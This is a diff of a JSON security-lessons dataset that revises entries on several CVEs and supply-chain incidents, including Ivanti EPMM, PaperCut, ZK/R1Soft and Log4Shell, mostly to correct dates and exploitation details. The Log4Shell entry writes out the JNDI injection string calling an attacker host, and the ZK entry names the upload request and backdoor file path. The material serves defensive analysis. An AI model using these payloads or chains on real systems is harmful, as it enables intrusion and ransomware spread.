         "adequacy": "Developer endpoints are seldom instrumented for IDE-extension behavior."
       },
       "response": {
-        "what_would_have_worked": "Upgrade to clean Nx Console 18.100.0; if 18.95.0 was installed on 2026-05-19, treat the host as compromised and rotate all developer credentials.",
+        "what_would_have_worked": "Upgrade to clean Nx Console 18.100.0; if 18.95.0 was installed on 2026-05-18, treat the host as compromised and rotate all developer credentials.",
         "was_this_required": true,
         "framework_requiring_it": "NIST 800-53 IR-4",
         "adequacy": "Mandatory; exposure window was short but the credential blast radius per host is large."
@@ -31529,7 +31529,7 @@
     "name": "node-ipc geo-targeted file-wiper protestware (RU/BY heart-emoji overwrite; peacenotwar dropper in 11.0.0+)",
     "lesson_date": "2026-05-30",
     "attack_vector": {
-      "description": "A trusted, legitimate package maintainer (node-ipc, ~1M weekly downloads, transitive via Vue CLI) authored a destructive payload directly into published versions 10.1.1/10.1.2 (2022-03-07/08): on require('node-ipc') the code resolved the host's public-IP geolocation and, for Russia/Belarus, recursively overwrote writable files with a heart character; a follow-on bundled the peacenotwar dropper (WITH-LOVE-FROM-AMERICA.txt, NVD-scoped into 11.0.0+). The payload ships in the MAIN MODULE, not a postinstall hook, so --ignore-scripts — the canonical post-Shai-Hulud npm mitigation — does NOT mitigate. Class: insider-maintainer protestware/sabotage, distinct from account-recovery takeover (node-ipc 2026 stealer) and typosquat.",
+      "description": "A trusted, legitimate package maintainer (node-ipc, ~1M weekly downloads, transitive via Vue CLI) authored a destructive payload directly into published versions 10.1.1/10.1.2 (2022-03-07/08): on require('node-ipc') the code resolved the host's public-IP geolocation and, for Russia/Belarus, recursively overwrote writable files with a heart character; a follow-on bundled the peacenotwar dropper (WITH-LOVE-FROM-AMERICA.txt, NVD-scoped into 11.0.0+). The payload ships in the MAIN MODULE, not a postinstall hook, so --ignore-scripts — the canonical post-Shai-Hulud npm mitigation — does NOT mitigate. Class: insider-maintainer protestware/sabotage, distinct from suspected account recovery (node-ipc 2026 stealer) and typosquat.",
       "privileges_required": "downstream consumer runs install resolving 10.1.1/10.1.2 (directly or transitively); payload fires automatically on require('node-ipc')",
       "complexity": "low for downstream consumers (automatic on module load); trivial for the maintainer (any owner with publish rights can author it)",
       "ai_factor": "Not AI-discovered, not AI-built. Hand-authored geo-gated wiper; the novelty is the trust-abuse + main-module delivery, not algorithmic."
@@ -48677,7 +48677,7 @@
     },
     "defense_chain": {
       "prevention": {
-        "what_would_have_worked": "Require authentication and enforce abuse-rate limiting on the endpoint (as Twilio ultimately did) so anonymous bulk lookups are impossible.",
+        "what_would_have_worked": "Require authentication on the endpoint, as Twilio now does, and enforce abuse-rate limiting so that bulk lookups fail even for an authenticated client.",
         "was_this_required": true,
         "framework_requiring_it": "CISA BOD 22-01 (KEV remediation, added 2024-07-23)",
         "adequacy": "Securing the endpoint stops future enumeration, but data already leaked to ShinyHunters cannot be recalled, so user-facing anti-phishing guidance is also needed."
@@ -50044,7 +50044,7 @@
     "attack_vector": {
       "description": "Users downloaded a trojanized JAVS Viewer 8.3.7 installer from the vendor's supply chain; the installer dropped a malicious fffmpeg.exe that beaconed to a C2 server and executed unauthorized PowerShell, granting attacker control of the courtroom recording host.",
       "privileges_required": "none from the victim's side beyond running the vendor installer (the CVSS PR:H reflects installer/admin context)",
-      "complexity": "low — running the signed vendor installer is sufficient; no additional exploitation needed",
+      "complexity": "low: running the installer from the vendor's download page is sufficient. It had a valid signature from Vanguard Tech Limited, not from the vendor.",
       "ai_factor": "Not AI-discovered — investigated and disclosed by Rapid7. No AI involvement documented."
     },
     "defense_chain": {
@@ -61373,7 +61373,7 @@
     "ai_discovery_date": "2023-07-28",
     "ai_assist_factor": "none",
     "attack_vector": {
-      "description": "An arbitrary file write reachable via path traversal in the EPMM admin interface; chained behind the CVE-2023-35078 auth bypass it lets an unauthenticated attacker plant a JSP web shell and execute code on the MDM appliance.",
+      "description": "An arbitrary file write reachable via path traversal in the EPMM admin interface; chained behind the CVE-2023-35078 auth bypass it lets an unauthenticated attacker write files and execute code on the MDM appliance.",
       "privileges_required": "none when chained with CVE-2023-35078 (nominally authenticated administrator for the file write alone)",
       "complexity": "low — the traversal payload is deterministic and the auth-bypass chain is publicly documented",
       "ai_factor": "Not AI-discovered — found by Ivanti during incident investigation. No AI involvement documented."
@@ -61386,7 +61386,7 @@
         "adequacy": "Patch is necessary but was unavailable during the zero-day window; network exposure reduction was the only pre-patch mitigation."
       },
       "detection": {
-        "what_would_have_worked": "Alerting on new .jsp files in the appliance web root and on traversal sequences in admin requests.",
+        "what_would_have_worked": "Alerting on new files in the appliance web root and on traversal sequences in admin requests.",
         "was_this_required": false,
         "framework_requiring_it": null,
         "adequacy": "Effective post-compromise but does not prevent the initial write; appliances rarely ship file-integrity monitoring by default."
@@ -61429,8 +61429,8 @@
       {
         "id": "NEW-CTRL-134",
         "name": "DEVICE-MANAGEMENT-GATEWAY-CONFIG-ENDPOINT-AUTH-INPUT-NEUTRALIZATION",
-        "description": "Ivanti EPMM (formerly MobileIron Core) is the device-management appliance this control governs, and the defect sits on its file-handling endpoint: an authenticated administrator can write arbitrary files onto the appliance through an unsanitized path traversal, and the attack path ends with a JSP web shell planted on the appliance filesystem. Bound to this product, the control means the EPMM administrative file-write endpoint authorizes its caller before the upload is processed at all, and normalizes and validates the destination path before the write executes, so a caller-supplied name cannot select which file gets written or where it lands. The authorization half is the load-bearing one here, and it is the reason the appliance's own account model gives no protection: this is chained behind CVE-2023-35078, an authentication bypass, so the attacker never holds an EPMM administrator account, the per-account privilege model is never consulted, and an attestation that every EPMM administrator authenticates at login passes cleanly while the file-write path stays open. Distinguishing test: on a staging EPMM, send the administrative file-write endpoint a request whose destination path resolves outside the intended directory (once unauthenticated and once as a low-privilege operator) and confirm both are refused before anything is written to disk. Precondition, and this is where the control is most often over-claimed: path sanitization is a property the vendor builds establish, not something this control implements. Until 11.10.0.3 / 11.9.1.2 / 11.8.1.2 is running, restricting which segments can reach the administrative interface bounds who can send the request but leaves the endpoint fully exploitable to anything inside the permitted segment, and it is unavailable wherever that interface must stay reachable for normal administration. There is no live-patch path and the upgrade restarts the appliance services, so an appliance that has taken the build but not restarted onto it is still executing the vulnerable handler and counts as exposed.",
-        "evidence": "CVE-2023-35081 is CWE-22. A path traversal in Ivanti EPMM 11.10.x < 11.10.0.3, 11.9.x < 11.9.1.2 and 11.8.x < 11.8.1.2 allows an authenticated administrator to write arbitrary files onto the appliance. The authenticated-admin file-write handler fails to sanitize path traversal. Chained behind the CVE-2023-35078 auth bypass, the file write lets an unauthenticated attacker plant a JSP web shell and execute code on the MDM appliance. A proof of concept is available. A fixed release is available and requires a reboot, and there is no live patch; the upgrade to 11.10.0.3 / 11.9.1.2 / 11.8.1.2 restarts the appliance services. CISA added it to its Known Exploited Vulnerabilities catalog on 2023-07-31, and active exploitation is confirmed. It has an RWEP score of 73 and a CVSS score of 7.2.",
+        "description": "Ivanti EPMM (formerly MobileIron Core) is the device-management appliance this control governs, and the defect sits on its file-handling endpoint: an authenticated administrator can write arbitrary files onto the appliance through an unsanitized path traversal, and the attack path ends with an attacker's file on the appliance filesystem. Bound to this product, the control means the EPMM administrative file-write endpoint authorizes its caller before the upload is processed at all, and normalizes and validates the destination path before the write executes, so a caller-supplied name cannot select which file gets written or where it lands. The authorization half is the load-bearing one here, and it is the reason the appliance's own account model gives no protection: this is chained behind CVE-2023-35078, an authentication bypass, so the attacker never holds an EPMM administrator account, the per-account privilege model is never consulted, and an attestation that every EPMM administrator authenticates at login passes cleanly while the file-write path stays open. Distinguishing test: on a staging EPMM, send the administrative file-write endpoint a request whose destination path resolves outside the intended directory (once unauthenticated and once as a low-privilege operator) and confirm both are refused before anything is written to disk. Precondition, and this is where the control is most often over-claimed: path sanitization is a property the vendor builds establish, not something this control implements. Until 11.10.0.3 / 11.9.1.2 / 11.8.1.2 is running, restricting which segments can reach the administrative interface bounds who can send the request but leaves the endpoint fully exploitable to anything inside the permitted segment, and it is unavailable wherever that interface must stay reachable for normal administration. There is no live-patch path and the upgrade restarts the appliance services, so an appliance that has taken the build but not restarted onto it is still executing the vulnerable handler and counts as exposed.",
+        "evidence": "CVE-2023-35081 is CWE-22. A path traversal in Ivanti EPMM 11.10.x < 11.10.0.3, 11.9.x < 11.9.1.2 and 11.8.x < 11.8.1.2 allows an authenticated administrator to write arbitrary files onto the appliance. The authenticated-admin file-write handler fails to sanitize path traversal. Chained behind the CVE-2023-35078 auth bypass, the file write lets an unauthenticated attacker write files and execute code on the MDM appliance. A proof of concept is available. A fixed release is available and requires a reboot, and there is no live patch; the upgrade to 11.10.0.3 / 11.9.1.2 / 11.8.1.2 restarts the appliance services. CISA added it to its Known Exploited Vulnerabilities catalog on 2023-07-31, and active exploitation is confirmed. It has an RWEP score of 73 and a CVSS score of 7.2.",
         "gap_closes": [
           "UK-CAF-B4",
           "ISO-27001-2022-A.8.8"
@@ -61439,8 +61439,8 @@
       {
         "id": "NEW-CTRL-032",
         "name": "PERIMETER-COMPROMISE-REBUILD-NOT-PATCH",
-        "description": "For EPMM this control decides what the word 'remediated' is allowed to mean. Zero-day exploitation of the CVE-2023-35078 + CVE-2023-35081 chain against internet-facing EPMM appliances is confirmed, including a compromise of a Norwegian government platform, and a CISA/NCSC-NO advisory (AA23-213A, 2023-08-01) documents web-shell deployment; the attack path plants a JSP web shell on the appliance. Upgrading to 11.10.0.3 / 11.9.1.2 / 11.8.1.2 closes the traversal but removes nothing already written through it — a JSP file dropped into the appliance before the upgrade survives the upgrade, and anything the appliance held while an attacker had code execution on it (administrative credentials, API keys, certificates, enrolment secrets) must be treated as read. So an EPMM that was reachable and below the fixed build during the exposure window is an incident item before it is a patch item: capture configuration and logs off the box first, rebuild the appliance from vendor media at the fixed build rather than upgrading in place, and rotate every credential the appliance held or that authenticated through it. The exposure window has to be dated from before the vendor advisory, not from it — this was exploited as a zero-day, with Ivanti shipping the fix on 2023-07-28 and KEV listing following on 2023-07-31, so an appliance that was internet-reachable in the weeks prior is in scope even though no advisory existed to act on. Precondition: rebuild-not-patch only produces a clean appliance if the restored configuration is itself reviewed rather than exported wholesale from the compromised instance, since an attacker with code execution could have modified it; and it does nothing for what already left the appliance, which is why the credential rotation half is not optional.",
-        "evidence": "Active exploitation of CVE-2023-35081 is confirmed. It was exploited as a zero-day, chained with CVE-2023-35078 to gain unauthenticated RCE on Ivanti EPMM (MobileIron Core) appliances, including a compromise of a Norwegian government platform. CISA/NCSC-NO advisory AA23-213A, issued 2023-08-01, documented web-shell deployment, and Ivanti shipped the fix on 2023-07-28. The attack plants a JSP web shell on the MDM appliance. CISA added it to its Known Exploited Vulnerabilities catalog on 2023-07-31. A proof of concept is available, and it has an RWEP score of 73. A fixed release is available in builds 11.10.0.3 / 11.9.1.2 / 11.8.1.2, and there is no live patch.",
+        "description": "For EPMM this control decides what the word 'remediated' is allowed to mean. Zero-day exploitation of the CVE-2023-35078 + CVE-2023-35081 chain against internet-facing EPMM appliances is confirmed, including a compromise of a Norwegian government platform, and CISA/NCSC-NO advisory AA23-213A (2023-08-01) reports that the actors implanted web shells on the compromised infrastructure. It lists likely web shell paths on the victim's Exchange server, and says NCSC-NO suspects that the actors also uploaded web shells to the EPMM device through CVE-2023-35081. Upgrading to 11.10.0.3 / 11.9.1.2 / 11.8.1.2 closes the traversal but removes nothing already written through it: a file dropped into the appliance before the upgrade survives the upgrade, and anything the appliance held while an attacker had code execution on it (administrative credentials, API keys, certificates, enrolment secrets) must be treated as read. So an EPMM that was reachable and below the fixed build during the exposure window is an incident item before it is a patch item: capture configuration and logs off the box first, rebuild the appliance from vendor media at the fixed build rather than upgrading in place, and rotate every credential the appliance held or that authenticated through it. The exposure window has to be dated from before the vendor advisory, not from it — this was exploited as a zero-day, with Ivanti shipping the fix on 2023-07-28 and KEV listing following on 2023-07-31, so an appliance that was internet-reachable in the weeks prior is in scope even though no advisory existed to act on. Precondition: rebuild-not-patch only produces a clean appliance if the restored configuration is itself reviewed rather than exported wholesale from the compromised instance, since an attacker with code execution could have modified it; and it does nothing for what already left the appliance, which is why the credential rotation half is not optional.",
+        "evidence": "Active exploitation of CVE-2023-35081 is confirmed. It was exploited as a zero-day, chained with CVE-2023-35078 to gain unauthenticated RCE on Ivanti EPMM (MobileIron Core) appliances, including a compromise of a Norwegian government platform. CISA/NCSC-NO advisory AA23-213A, issued 2023-08-01, reports that the actors implanted web shells on the compromised infrastructure, and says NCSC-NO suspects that they uploaded web shells to the EPMM device through CVE-2023-35081. Ivanti shipped the fix on 2023-07-28. CISA added it to its Known Exploited Vulnerabilities catalog on 2023-07-31. A proof of concept is available, and it has an RWEP score of 73. A fixed release is available in builds 11.10.0.3 / 11.9.1.2 / 11.8.1.2, and there is no live patch.",
         "gap_closes": [
           "NIST-800-53-SI-2",
           "AU-Essential-8-Patch",
@@ -61450,8 +61450,8 @@
       {
         "id": "NEW-CTRL-037",
         "name": "FLEET-COMPROMISE-IR-PLAYBOOK",
-        "description": "EPMM is the control plane for an organization's mobile estate, so code execution on it is not a single-appliance incident; it is authority over every enrolled device. The exploitation record makes that concrete: a chained zero-day yielding RCE on the MDM appliance, a web shell deployed per AA23-213A, and a government platform compromised. The playbook this CVE demands is therefore fleet-wide and has to be written before it is needed: revoke and re-issue any certificate the compromised EPMM issued or pushed, invalidate device trust state so an enrolled handset must re-establish it, audit every configuration profile and policy pushed since the start of the exposure window against a known-good baseline, define the criteria under which an enrolled device is quarantined rather than trusted, and rotate credentials for any account that authenticated through the appliance during that window. Sequencing matters on this CVE specifically: the appliance must be rebuilt to the fixed build first, because pushing revocations and fresh profiles from an appliance an attacker still controls hands the attacker the new material. Precondition: this is damage-bounding, not closure; it does not remove the traversal, which needs the 11.10.0.3 / 11.9.1.2 / 11.8.1.2 build and the appliance-service restart that build requires. It is also only executable against records held off the appliance: an attacker with code execution on EPMM can edit what the appliance's own profile-push and enrollment history say, so the audit needs an external copy of that history or it audits the attacker's version of events.",
-        "evidence": "CVE-2023-35081 affects Ivanti Endpoint Manager Mobile (EPMM, formerly MobileIron Core), a mobile device management appliance. When the file write is chained behind CVE-2023-35078, an unauthenticated attacker can plant a JSP web shell and execute code on the MDM appliance. Zero-day exploitation is confirmed, a Norwegian government platform was compromised, and CISA/NCSC-NO advisory AA23-213A (2023-08-01) documented web-shell deployment. A fixed release is available and requires a reboot. There is no live patch, and the upgrade to 11.10.0.3 / 11.9.1.2 / 11.8.1.2 restarts the appliance services. CISA added it to its Known Exploited Vulnerabilities catalog on 2023-07-31.",
+        "description": "EPMM is the control plane for an organization's mobile estate, so code execution on it is not a single-appliance incident; it is authority over every enrolled device. The exploitation record makes that concrete: a chained zero-day yielding RCE on the MDM appliance, web shells implanted on the victim's infrastructure per AA23-213A, and a government platform compromised. The playbook this CVE demands is therefore fleet-wide and has to be written before it is needed: revoke and re-issue any certificate the compromised EPMM issued or pushed, invalidate device trust state so an enrolled handset must re-establish it, audit every configuration profile and policy pushed since the start of the exposure window against a known-good baseline, define the criteria under which an enrolled device is quarantined rather than trusted, and rotate credentials for any account that authenticated through the appliance during that window. Sequencing matters on this CVE specifically: the appliance must be rebuilt to the fixed build first, because pushing revocations and fresh profiles from an appliance an attacker still controls hands the attacker the new material. Precondition: this is damage-bounding, not closure; it does not remove the traversal, which needs the 11.10.0.3 / 11.9.1.2 / 11.8.1.2 build and the appliance-service restart that build requires. It is also only executable against records held off the appliance: an attacker with code execution on EPMM can edit what the appliance's own profile-push and enrollment history say, so the audit needs an external copy of that history or it audits the attacker's version of events.",
+        "evidence": "CVE-2023-35081 affects Ivanti Endpoint Manager Mobile (EPMM, formerly MobileIron Core), a mobile device management appliance. When the file write is chained behind CVE-2023-35078, an unauthenticated attacker can write files and execute code on the MDM appliance. Zero-day exploitation is confirmed and a Norwegian government platform was compromised. CISA/NCSC-NO advisory AA23-213A (2023-08-01) reports web shells on the compromised infrastructure, with likely paths on the Exchange server, and says NCSC-NO suspects uploads to the EPMM device. A fixed release is available and requires a reboot. There is no live patch, and the upgrade to 11.10.0.3 / 11.9.1.2 / 11.8.1.2 restarts the appliance services. CISA added it to its Known Exploited Vulnerabilities catalog on 2023-07-31.",
         "gap_closes": [
           "NIS2-Art21-patch-management",
           "ISO-27001-2022-A.8.8"
@@ -66589,7 +66589,7 @@
       "NIST-800-53-SI-2": {
         "covered": true,
         "adequate": false,
-        "gap": "SI-2's remediation window was outpaced by mass exploitation: PaperCut servers were compromised within days of the 2023-03 fix, so organisations that patched on a normal monthly SI-2 cadence were breached before they applied 20.1.7/21.2.11/22.0.9."
+        "gap": "PaperCut released 20.1.7/21.2.11/22.0.9 on 2023-03-08 and exploitation began in mid-April 2023, about five weeks later. Organizations that had not applied the fix within about a month were exposed, and SI-2 sets no shorter deadline for an internet-facing print server."
       },
       "NIS2-Art21-patch-management": {
         "covered": true,
@@ -66634,8 +66634,8 @@
       {
         "id": "NEW-CTRL-032",
         "name": "PERIMETER-COMPROMISE-REBUILD-NOT-PATCH",
-        "description": "This is the internet-facing pre-auth-RCE-under-active-exploitation case the control exists for, arriving on a print server rather than a firewall: PaperCut MF/NG servers exposed on 9191/9192 allowed unauthenticated code execution as SYSTEM, the flaw was mass-exploited within weeks of disclosure by Cl0p and LockBit ransomware affiliates, the Bl00dy gang and nation-state activity, and CISA added it to its Known Exploited Vulnerabilities catalog on 2023-04-21 with ransomware use recorded as Known. The requirement for this product is that the default incident response for any PaperCut server that was reachable during that window is configuration capture, rebuild and credential rotation (the print-system service account, the administrative credentials the bypass hands over, and any credential the server held or that transited it) rather than upgrading in place to 20.1.7/21.2.11/22.0.9 and closing the remediation ticket. This is precisely the shape of the flaw-remediation gap recorded on this entry: organizations patching on a normal monthly cadence were breached before they applied the fix, so for those servers 'patched' and 'not compromised' are two different findings, and because the primitive is code execution as SYSTEM, nothing the upgrade performs removes what was installed beforehand. Precondition: the upgrade here is a service upgrade rather than a host reboot, which makes patch-in-place cheap and fast. That low cost is exactly what makes it the reflexive default that skips the compromise assessment, so the rebuild decision has to be taken deliberately and written into the runbook in advance rather than weighed per incident.",
-        "evidence": "CISA added it to its Known Exploited Vulnerabilities catalog on 2023-04-21, and active exploitation is confirmed. It was mass-exploited within weeks of disclosure and used by Cl0p and LockBit ransomware affiliates and the Bl00dy gang, plus nation-state activity. CISA's KEV entry records ransomware use as Known. It is a preauth RCE as SYSTEM on internet-exposed print servers. A proof of concept is available. Remediation is a service upgrade rather than a host reboot. The NIST-800-53-SI-2 gap records that PaperCut servers were compromised within days of the 2023-03 fix, so organizations that patched on a normal monthly SI-2 cadence were breached before they applied 20.1.7/21.2.11/22.0.9; the ISO-27001-2022-A.8.8 gap records these servers internet-exposed on 9191/9192.",
+        "description": "This is the internet-facing pre-auth-RCE-under-active-exploitation case the control exists for, arriving on a print server rather than a firewall: PaperCut MF/NG servers exposed on 9191/9192 allowed unauthenticated code execution as SYSTEM, the flaw was mass-exploited within weeks of disclosure by Cl0p and LockBit ransomware affiliates, the Bl00dy gang and nation-state activity, and CISA added it to its Known Exploited Vulnerabilities catalog on 2023-04-21 with ransomware use recorded as Known. The requirement for this product is that the default incident response for any PaperCut server that was reachable during that window is configuration capture, rebuild and credential rotation (the print-system service account, the administrative credentials the bypass hands over, and any credential the server held or that transited it) rather than upgrading in place to 20.1.7/21.2.11/22.0.9 and closing the remediation ticket. This matches the flaw-remediation gap recorded on this entry: organizations that had not applied the 2023-03-08 fix by mid-April 2023 were exposed to exploitation before they patched, so for those servers 'patched' and 'not compromised' are two different findings, and because the primitive is code execution as SYSTEM, nothing the upgrade performs removes what was installed beforehand. Precondition: the upgrade here is a service upgrade rather than a host reboot, which makes patch-in-place cheap and fast. That low cost is exactly what makes it the reflexive default that skips the compromise assessment, so the rebuild decision has to be taken deliberately and written into the runbook in advance rather than weighed per incident.",
+        "evidence": "CISA added it to its Known Exploited Vulnerabilities catalog on 2023-04-21, and active exploitation is confirmed. It was mass-exploited within weeks of disclosure and used by Cl0p and LockBit ransomware affiliates and the Bl00dy gang, plus nation-state activity. CISA's KEV entry records ransomware use as Known. It is a preauth RCE as SYSTEM on internet-exposed print servers. A proof of concept is available. Remediation is a service upgrade rather than a host reboot. The NIST-800-53-SI-2 gap records that PaperCut released 20.1.7/21.2.11/22.0.9 on 2023-03-08 and that exploitation began in mid-April 2023, about five weeks later, so organizations that had not applied the fix within about a month were exposed; the ISO-27001-2022-A.8.8 gap records these servers internet-exposed on 9191/9192.",
         "gap_closes": [
           "NIST-800-53-SI-2"
         ]
@@ -70754,7 +70754,7 @@
     "ai_discovery_date": "2023-02-27",
     "ai_assist_factor": "none",
     "attack_vector": {
-      "description": "An unauthenticated POST to /zkau/upload carrying uuid=, sid=, dtid= and a nextURI= parameter makes the ZK AuUploader servlet forward the request to an internal URI and return files from the web context, including WEB-INF configuration and secret IDs. Against ConnectWise R1Soft Server Backup Manager, operators used the leaked secret IDs to upload a malicious JDBC database driver — dropped as {r1soft_install}/bin/mysql.jar containing Driver.class — to gain code execution on the backup server, then used the R1Soft REST API to push payloads and Lockbit ransomware to high-privilege agents on every registered downstream host.",
+      "description": "An unauthenticated POST to /zkau/upload carrying uuid=, sid=, dtid= and a nextURI= parameter makes the ZK AuUploader servlet forward the request to an internal URI and return files from the web context, including WEB-INF configuration and secret IDs. Against ConnectWise R1Soft Server Backup Manager, attackers used the leaked secret IDs to upload a malicious JDBC database driver (dropped as {r1soft_install}/bin/mysql.jar containing Driver.class) that gave them a backdoor on the backup server. Huntress's proof of concept shows that the same access can push LockBit ransomware through the R1Soft REST API to the high-privilege agents on every registered downstream host.",
       "privileges_required": "none — PR:N; the AuUploader request requires no authentication and no session",
       "complexity": "low — AC:L for the base file read, a single deterministic request with no race; the escalation to fleet-wide RCE needs the follow-on JDBC-driver upload, but that path is documented in public PoCs and in NCC Group Fox-IT's forensics",
       "ai_factor": "Not AI-discovered — Markus Wulftange of Code White GmbH reported it to Potix in May 2022 with fixes released 2022-05-04; the RCE chain against R1Soft was disclosed by Huntress in October 2022 and reconstructed forensically by NCC Group Fox-IT in February 2023. No AI tooling credited."
@@ -70776,14 +70776,14 @@
         "what_would_have_worked": "Rebuild the backup manager rather than cleaning it, remove r1soft-cdp-server-mysql-driver*.jar from /tmp along with the planted mysql.jar and Driver.class, rotate every agent credential, and treat all downstream hosts carrying a registered high-privilege agent as inside the blast radius.",
         "was_this_required": false,
         "framework_requiring_it": null,
-        "adequacy": "Because the backup channel was the ransomware distribution path, response has to cover the protected estate and the recovery data itself — restoring from backups produced by a compromised manager reintroduces the compromise."
+        "adequacy": "Because the backup channel can become a ransomware distribution path, response has to cover the protected estate and the recovery data itself — restoring from backups produced by a compromised manager reintroduces the compromise."
       }
     },
     "framework_coverage": {
       "NIST-800-53-AC-6": {
         "covered": true,
         "adequate": false,
-        "gap": "Least privilege is the control the R1Soft architecture contradicts: agents run with high privileges on every connected host, so a single unauthenticated file read on the backup server converted directly into privileged execution across the fleet — AC-6 would have bounded a blast radius the trusted-agent design deliberately maximised."
+        "gap": "Least privilege is the control the R1Soft architecture contradicts: agents run with high privileges on every connected host, so a single unauthenticated file read on the backup server can be turned into privileged execution across the fleet. AC-6 would have bounded a blast radius the trusted-agent design deliberately maximised."
       },
       "DORA-Art28": {
         "covered": true,
@@ -70798,12 +70798,12 @@
       "AU-Essential-8-Backup": {
         "covered": true,
         "adequate": false,
-        "gap": "The control presumes the backup system is a trustworthy recovery asset, but here it became the ransomware distribution channel, with Lockbit pushed through the very agents that exist to protect the estate — maturity in this control was measuring the strength of the attack path."
+        "gap": "The control presumes the backup system is a trustworthy recovery asset, but a compromised manager can push code, including ransomware, through the agents that exist to protect the estate. Maturity in this control does not measure that risk."
       },
       "ISO-27001-2022-A.8.13": {
         "covered": true,
         "adequate": false,
-        "gap": "A.8.13 takes backup-system integrity as an assumption rather than something to verify, yet the compromise entered through the backup manager's own web framework and used the backup channel to reach production — the safeguard inverted into the vector that defeats recovery."
+        "gap": "A.8.13 takes backup-system integrity as an assumption rather than something to verify, yet the compromise entered through the backup manager's own web framework, and a compromised manager can use the backup channel to reach production and defeat recovery."
       }
     },
     "new_control_requirements": [
@@ -70811,7 +70811,7 @@
         "id": "NEW-CTRL-054",
         "name": "BACKUP-TIER-NETWORK-ISOLATION",
         "description": "Backup-orchestration appliances and backup-data destinations must be network-isolated from the data-plane networks they protect. Management surfaces must be reachable only from operator subnets; backup-data paths must use unidirectional or pull-only patterns from the backup tier to the protected systems where possible.",
-        "evidence": "CVE-2022-36537 let an unauthenticated POST to /zkau/upload read WEB-INF secrets from an internet-exposed ConnectWise R1Soft Server Backup Manager; the leaked secret IDs became a malicious mysql.jar on the manager and then LockBit pushed through high-privilege agents on every registered downstream host. Restricting the management surface to operator subnets and using pull-only backup paths bounds the fleet-wide privileged reach the trusted-agent design deliberately maximised.",
+        "evidence": "CVE-2022-36537 let an unauthenticated POST to /zkau/upload read WEB-INF secrets from an internet-exposed ConnectWise R1Soft Server Backup Manager; the leaked secret IDs let attackers plant a malicious mysql.jar on the manager, and Huntress showed that the manager can then push ransomware through high-privilege agents to every registered downstream host. Restricting the management surface to operator subnets and using pull-only backup paths bounds the fleet-wide privileged reach the trusted-agent design deliberately maximised.",
         "gap_closes": [
           "ISO-27001-2022-A.8.13",
           "NIST-800-53-AC-6"
@@ -70831,7 +70831,7 @@
         "id": "NEW-CTRL-037",
         "name": "FLEET-COMPROMISE-IR-PLAYBOOK",
         "description": "Pre-rehearsed IR playbook for fleet-control-plane compromise including: MDM-pushed certificate revocation, device-trust-state invalidation, configuration-profile audit since the suspected compromise window, downstream device-quarantine criteria, and credential rotation for any account that authenticated through a compromised fleet device during the exposure period.",
-        "evidence": "CVE-2022-36537 turned the backup fleet's control plane into the ransomware distribution channel, and NCC Group Fox-IT found hundreds of managers already backdoored with a planted mysql.jar, a Driver.class and a ZK filter named fa0sifjasfjai0fja — so upgrading over an implant changes nothing. The playbook has to define agent-credential rotation, quarantine criteria for every downstream host carrying a registered high-privilege agent, and the rule that restores from a compromised manager reintroduce the compromise.",
+        "evidence": "Through CVE-2022-36537 the backup fleet's control plane can become a ransomware distribution channel, and NCC Group Fox-IT found hundreds of managers already backdoored with a planted mysql.jar, a Driver.class and a ZK filter named fa0sifjasfjai0fja — so upgrading over an implant changes nothing. The playbook has to define agent-credential rotation, quarantine criteria for every downstream host carrying a registered high-privilege agent, and the rule that restores from a compromised manager reintroduce the compromise.",
         "gap_closes": [
           "AU-Essential-8-Backup"
         ]
@@ -126558,7 +126558,7 @@
     "ai_discovery_date": null,
     "ai_assist_factor": "none",
     "attack_vector": {
-      "description": "Any string an application logs can carry ${jndi:ldap://attacker/x}; log4j-core resolves it, contacts the attacker's endpoint and loads the class returned, executing in the JVM. Reported by Chen Zhaojun of the Alibaba Cloud Security Team; fixed in 2.3.1, 2.12.2 and 2.15.0 on 2021-12-09 and 2021-12-10, with 2.16.0 removing message lookups entirely. KEV-listed 2021-12-10 with a 2021-12-24 deadline and Exploit-DB 50592 published 2021-12-14. CISA's AA22-320A documents Iranian government-sponsored actors exploiting it on an unpatched VMware Horizon server between mid-June and mid-July 2022, deploying XMRig, moving laterally to the domain controller, harvesting credentials and implanting Ngrok reverse proxies - six months after fixed releases existed.",
+      "description": "Any string an application logs can carry ${jndi:ldap://attacker/x}; log4j-core resolves it, contacts the attacker's endpoint and loads the class returned, executing in the JVM. Reported by Chen Zhaojun of the Alibaba Cloud Security Team; fixed in 2.3.1, 2.12.2 and 2.15.0 on 2021-12-09 and 2021-12-10, with 2.16.0 removing message lookups entirely. KEV-listed 2021-12-10 with a 2021-12-24 deadline and Exploit-DB 50592 published 2021-12-14. CISA's AA22-320A documents Iranian government-sponsored actors exploiting it on an unpatched VMware Horizon server in February 2022, about two months after fixed releases existed, deploying XMRig, moving laterally to the domain controller, harvesting credentials and implanting Ngrok reverse proxies. CISA's response ran from mid-June to mid-July 2022.",
       "privileges_required": "none - an unauthenticated string in any logged field",
       "complexity": "low - single-string injection, no memory-corruption reliability question; the only precondition is outbound reach from the JVM to the attacker's LDAP or RMI endpoint",
       "ai_factor": "None. Human discovery, manual weaponisation; public exploit code within five days without automated variant generation."
@@ -126580,7 +126580,7 @@
         "what_would_have_worked": "Treat any internet-reachable Java service that was running a vulnerable log4j-core build as potentially compromised rather than merely exposed, and hunt on the AA22-320A pattern: mining processes, lateral movement toward the domain controller, credential harvesting and reverse-proxy persistence. Rotate credentials reachable from the affected JVM. For appliances, follow the vendor's advisory rather than patching the embedded jar in place, since an unsupported modification can be reverted by the next vendor update.",
         "was_this_required": false,
         "framework_requiring_it": null,
-        "adequacy": "Necessary and frequently skipped. AA22-320A's intrusion began roughly six months after the fix shipped, which means the population that needed hunting was not the one that patched late but the one that never knew it was running the component."
+        "adequacy": "Necessary and frequently skipped. AA22-320A's intrusion began in February 2022, about two months after the fix shipped, and CISA first identified suspected activity in April 2022, which means the population that needed hunting was not the one that patched late but the one that never knew it was running the component."
       }
     },
     "framework_coverage": {
@@ -126607,7 +126607,7 @@
       "UK-CAF-B4": {
         "covered": true,
         "adequate": false,
-        "gap": "B4 creates no duty to know which libraries a purchased product embeds. Confirming the product is on a vendor-supported build returns clean while the embedded library stays vulnerable, which is the shape of the mid-2022 AA22-320A intrusion."
+        "gap": "B4 creates no duty to know which libraries a purchased product embeds. Confirming the product is on a vendor-supported build returns clean while the embedded library stays vulnerable, which is the shape of the February 2022 intrusion in AA22-320A."
       },
       "AU-Essential-8-Patch": {
         "covered": true,
@@ -126630,7 +126630,7 @@
         "id": "NEW-CTRL-021",
         "name": "TIER-3-DEPENDENCY-INVENTORY",
         "description": "Supply chain inventory must extend to tier-3 dependencies (dependencies of dependencies of direct dependencies).",
